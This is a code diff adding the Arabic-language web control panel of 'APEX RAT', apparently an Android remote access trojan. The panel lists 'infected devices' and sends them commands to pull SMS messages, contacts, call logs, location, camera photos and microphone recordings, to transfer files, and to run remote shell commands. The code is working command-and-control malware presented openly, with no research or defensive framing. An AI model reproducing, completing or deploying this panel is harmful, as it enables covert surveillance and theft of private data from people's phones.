@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>APEX RAT — لوحة التحكم</title>
+<style>
+:root{--bg:#080b12;--panel:#0f1522;--line:#1e2a3d;--txt:#dbe6f5;--dim:#7b8ba3;--acc:#00e5a0;--warn:#ffb020;--bad:#ff4d6d}
+*{box-sizing:border-box;margin:0;padding:0}
+[hidden]{display:none!important}
+body{background:radial-gradient(1200px 600px at 80% -10%,#0d2030,var(--bg));color:var(--txt);font:14px/1.6 "Segoe UI",Tahoma,sans-serif;min-height:100vh}
+header{display:flex;align-items:center;gap:14px;padding:14px 20px;border-bottom:1px solid var(--line);background:#0a0f19cc;backdrop-filter:blur(8px);position:sticky;top:0;z-index:9}
+.logo{font-weight:800;letter-spacing:2px;color:var(--acc)}
+.logo span{color:var(--txt)}
+.pill{margin-inline-start:auto;font-size:12px;padding:4px 12px;border:1px solid var(--line);border-radius:99px;color:var(--dim)}
+.pill.on{color:var(--acc);border-color:#0a5}
+main{display:grid;grid-template-columns:300px 1fr;gap:16px;padding:16px;max-width:1500px;margin:auto}
+@media(max-width:860px){main{grid-template-columns:1fr}}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:14px;overflow:hidden}
+.card h2{font-size:12px;letter-spacing:1px;color:var(--dim);padding:12px 14px;border-bottom:1px solid var(--line);font-weight:600}
+#devs{max-height:70vh;overflow:auto}
+.dev{padding:11px 14px;border-bottom:1px solid #131c2b;cursor:pointer;display:flex;gap:10px;align-items:center}
+.dev:hover{background:#131d2c}
+.dev.sel{background:#0d2a24;box-shadow:inset 3px 0 0 var(--acc)}
+.dot{width:8px;height:8px;border-radius:50%;background:#3a4658;flex:0 0 auto}
+.dot.on{background:var(--acc);box-shadow:0 0 8px var(--acc)}
+.dev b{display:block;font-size:13px}
+.dev small{color:var(--dim);font-size:11px;direction:ltr;display:block}
+.tabs{display:flex;gap:6px;padding:10px;border-bottom:1px solid var(--line);flex-wrap:wrap}
+.tab{background:#131d2c;border:1px solid var(--line);color:var(--dim);padding:6px 14px;border-radius:9px;cursor:pointer;font-size:12px}
+.tab.on{background:var(--acc);color:#04120d;border-color:var(--acc);font-weight:700}
+.pane{padding:14px;min-height:340px}
+#term{background:#05080e;border:1px solid var(--line);border-radius:10px;height:300px;overflow:auto;padding:10px;font:12px/1.5 ui-monospace,Consolas,monospace;direction:ltr;text-align:left;white-space:pre-wrap;word-break:break-all}
+#term .c{color:var(--acc)}#term .r{color:#9fb4cc}#term .e{color:var(--bad)}
+.row{display:flex;gap:8px;margin-top:10px}
+input,select,textarea{background:#0a1220;border:1px solid var(--line);color:var(--txt);border-radius:9px;padding:9px 12px;font:inherit;width:100%}
+input:focus,textarea:focus{outline:1px solid var(--acc)}
+button{background:var(--acc);color:#04120d;border:0;border-radius:9px;padding:9px 18px;font-weight:700;cursor:pointer;white-space:nowrap}
+button.ghost{background:#131d2c;color:var(--txt);border:1px solid var(--line);font-weight:500}
+button:disabled{opacity:.45;cursor:not-allowed}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(140px,1fr));gap:8px}
+.grid button{background:#131d2c;color:var(--txt);border:1px solid var(--line);font-weight:500;font-size:12px;padding:10px 6px}
+.grid button:hover{border-color:var(--acc);color:var(--acc)}
+table{width:100%;border-collapse:collapse;font-size:12px}
+td,th{padding:7px 9px;border-bottom:1px solid #131c2b;text-align:right}
+th{color:var(--dim);font-weight:600}
+a{color:var(--acc);text-decoration:none}
+.empty{color:var(--dim);text-align:center;padding:40px 10px;font-size:13px}
+</style>
+</head>
+<body>
+<header>
+  <div class="logo">APEX<span>RAT</span></div>
+  <div class="pill" id="wsState">غير متصل</div>
+</header>
+
+<main>
+  <section class="card">
+    <h2>الأجهزة المصابة (<span id="devCount">0</span>)</h2>
+    <div id="devs"><div class="empty">لا توجد أجهزة بعد…</div></div>
+  </section>
+
+  <section class="card">
+    <h2 id="devTitle">اختر جهازاً من القائمة</h2>
+    <div class="tabs" id="tabs" hidden>
+      <div class="tab on" data-pane="pane-cmd">أوامر</div>
+      <div class="tab" data-pane="pane-term">طرفية</div>
+      <div class="tab" data-pane="pane-files">ملفات</div>
+    </div>
+
+    <div class="pane" id="pane-cmd" hidden>
+      <div class="grid" id="quick"></div>
+      <div class="row">
+        <input id="argBox" placeholder="وسيط الأمر (مسار / رقم / نص)">
+        <button id="sendArg">تنفيذ</button>
+      </div>
+    </div>
+
+    <div class="pane" id="pane-term" hidden>
+      <div id="term"></div>
+      <div class="row">
+        <input id="shellBox" placeholder="ls -la /sdcard" dir="ltr">
+        <button id="sendShell">إرسال</button>
+      </div>
+    </div>
+
+    <div class="pane" id="pane-files" hidden>
+      <table><thead><tr><th>الملف</th><th>الحجم</th><th></th></tr></thead><tbody id="files"></tbody></table>
+    </div>
+  </section>
+</main>
+
+<script>
+const KEY = new URLSearchParams(location.search).get("p") || "";
+const $id = (x) => document.getElementById(x);
+const qs = (s, r = document) => r.querySelector(s);
+const qsa = (s, r = document) => [...r.querySelectorAll(s)];
+let current = null, socket = null;
+
+const QUICK = [
+  ["ping", "نبضة"], ["info", "معلومات الجهاز"], ["sms", "الرسائل"],
+  ["contacts", "جهات الاتصال"], ["calllog", "سجل المكالمات"],
+  ["loc", "الموقع"], ["cam", "صورة كاميرا"], ["mic", "تسجيل ميكروفون"],
+  ["ls", "تصفح مجلد"], ["dl", "سحب ملف"], ["ul", "رفع ملف"],
+  ["toast", "رسالة منبثقة"], ["open", "فتح رابط"], ["vib", "اهتزاز"],
+  ["notif", "إشعار"], ["apps", "التطبيقات المثبتة"]
+];
+
+function api(path, opts = {}) {
+  opts.headers = Object.assign({ "X-Apex-Key": KEY }, opts.headers || {});
+  return fetch(path, opts).then(async (r) => {
+    if (!r.ok) throw new Error((await r.text()) || r.status);
+    return r.headers.get("content-type")?.includes("json") ? r.json() : r.blob();
+  });
+}
+
+function log(text, cls = "r") {
+  const box = $id("term");
+  const line = document.createElement("div");
+  line.className = cls;
+  line.textContent = text;
+  box.appendChild(line);
+  box.scrollTop = box.scrollHeight;
+}
+
+async function loadDevices() {
+  try {
+    const list = await api("/api/devices");
+    const box = $id("devs");
+    $id("devCount").textContent = list.length;
+    if (!list.length) { box.innerHTML = '<div class="empty">لا توجد أجهزة بعد…</div>'; return; }
+    box.innerHTML = "";
+    list.forEach((d) => {
+      const row = document.createElement("div");
+      row.className = "dev" + (d.uid === current ? " sel" : "");
+      row.innerHTML = `<span class="dot ${d.online ? "on" : ""}"></span>
+        <span><b>${d.brand} ${d.model}</b><small>${d.ip} · SDK ${d.sdk}</small></span>`;
+      row.onclick = () => select(d.uid, `${d.brand} ${d.model}`);
+      box.appendChild(row);
+    });
+  } catch (err) { log("خطأ في جلب الأجهزة: " + err.message, "e"); }
+}
+
+async function select(uid, label) {
+  current = uid;
+  $id("devTitle").textContent = label;
+  $id("tabs").hidden = false;
+  $id("pane-cmd").hidden = false;
+  $id("pane-term").hidden = true;
+  $id("pane-files").hidden = true;
+  qsa(".tab").forEach((t) => t.classList.toggle("on", t.dataset.pane === "pane-cmd"));
+  $id("term").innerHTML = "";
+  await loadDevices();
+  await loadHistory();
+}
+
+async function loadHistory() {
+  if (!current) return;
+  try {
+    const data = await api("/api/history?uid=" + encodeURIComponent(current));
+    $id("term").innerHTML = "";
+    data.results.slice().reverse().forEach((r) => log(r.body));
+    const tb = $id("files");
+    tb.innerHTML = data.files.length ? "" : '<tr><td colspan="3" class="empty">لا ملفات</td></tr>';
+    data.files.forEach((f) => {
+      const tr = document.createElement("tr");
+      tr.innerHTML = `<td>${f.name}</td><td>${(f.size / 1024).toFixed(1)} KB</td>
+        <td><a href="#" data-fid="${f.id}">تنزيل</a></td>`;
+      tr.querySelector("a").onclick = (ev) => { ev.preventDefault(); download(f.id, f.name); };
+      tb.appendChild(tr);
+    });
+  } catch (err) { log("خطأ في السجل: " + err.message, "e"); }
+}
+
+async function download(fid, name) {
+  const blob = await api("/api/file/" + fid);
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement("a");
+  a.href = url; a.download = name; a.click();
+  URL.revokeObjectURL(url);
+}
+
+async function send(cmd, args = "") {
+  if (!current) return;
+  log("$ " + cmd + (args ? " " + args : ""), "c");
+  try {
+    await api("/api/cmd", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ uid: current, cmd, args })
+    });
+  } catch (err) { log("فشل الإرسال: " + err.message, "e"); }
+}
+
+function buildQuick() {
+  const box = $id("quick");
+  QUICK.forEach(([cmd, label]) => {
+    const b = document.createElement("button");
+    b.textContent = label;
+    b.onclick = () => {
+      const needsArg = ["ls", "dl", "ul", "toast", "open", "notif"].includes(cmd);
+      if (needsArg) { $id("argBox").value = ""; $id("argBox").focus(); $id("argBox").dataset.cmd = cmd; }
+      else send(cmd);
+    };
+    box.appendChild(b);
+  });
+}
+
+function connect() {
+  const proto = location.protocol === "https:" ? "wss" : "ws";
+  socket = new WebSocket(`${proto}://${location.host}/ws?p=${encodeURIComponent(KEY)}`);
+  socket.onopen = () => { $id("wsState").textContent = "متصل"; $id("wsState").classList.add("on"); };
+  socket.onclose = () => {
+    $id("wsState").textContent = "انقطع — إعادة محاولة";
+    $id("wsState").classList.remove("on");
+    setTimeout(connect, 3000);
+  };
+  socket.onmessage = (ev) => {
+    const msg = JSON.parse(ev.data);
+    if (msg.event === "device") loadDevices();
+    if (msg.event === "result" && msg.data.uid === current) log(msg.data.body);
+    if (msg.event === "file" && msg.data.uid === current) loadHistory();
+  };
+}
+
+$id("sendArg").onclick = () => {
+  const cmd = $id("argBox").dataset.cmd || "shell";
+  send(cmd, $id("argBox").value.trim());
+  $id("argBox").value = "";
+};
+$id("sendShell").onclick = () => {
+  const v = $id("shellBox").value.trim();
+  if (v) { send("shell", v); $id("shellBox").value = ""; }
+};
+$id("shellBox").onkeydown = (ev) => { if (ev.key === "Enter") $id("sendShell").click(); };
+qsa(".tab").forEach((t) => t.onclick = () => {
+  qsa(".tab").forEach((x) => x.classList.remove("on"));
+  t.classList.add("on");
+  ["pane-cmd", "pane-term", "pane-files"].forEach((p) => $id(p).hidden = p !== t.dataset.pane);
+});
+
+buildQuick();
+loadDevices();
+connect();
+setInterval(loadDevices, 8000);
+</script>
+</body>
+</html>
